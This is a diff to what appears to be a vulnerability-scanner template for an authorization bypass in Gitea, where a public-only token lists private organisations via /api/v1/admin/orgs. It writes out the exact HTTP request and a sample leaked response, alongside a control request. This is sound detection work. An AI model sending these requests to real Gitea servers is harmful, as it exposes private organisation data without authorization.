@@ -20,7 +20,6 @@ info:
   targets:
     - gitea
   cve: CVE-2026-117635
-  cwe: CWE-284
   cvss:
     score: "8.1"
     severity: high
@@ -47,12 +46,14 @@ info:
 vulnerabilities:
   - id: public_only_admin_bypass
     name: "Public-only token reaches private orgs via /api/v1/admin/orgs"
+    cwe: CWE-284
     description: |
       The public-only restriction is enforced on /api/v1/orgs/{org} (403) but not on
       the admin route group, so the same token lists all organizations including private
       ones through /api/v1/admin/orgs.
     endpoint: /api/v1/admin/orgs
     method: GET
+    auth_required: true
     request: |
       GET /api/v1/admin/orgs?limit=50 HTTP/1.1
       Host: {{Hostname}}
@@ -65,12 +66,15 @@ vulnerabilities:
       [{"id":2,"name":"secretorg","full_name":"","visibility":"private"}]
   - id: public_only_control_refusal
     name: "Control: public-only token refused on normal org route"
+    cwe: CWE-284
     description: |
       On a normal route the public-only restriction is correctly enforced, returning
       403 with the scope-limited message. This confirms the token is genuinely
       public-only and isolates the admin-route bypass.
     endpoint: /api/v1/orgs/secretorg
     method: GET
+    auth_required: true
+    vulnerable: false
     request: |
       GET /api/v1/orgs/secretorg HTTP/1.1
       Host: {{Hostname}}
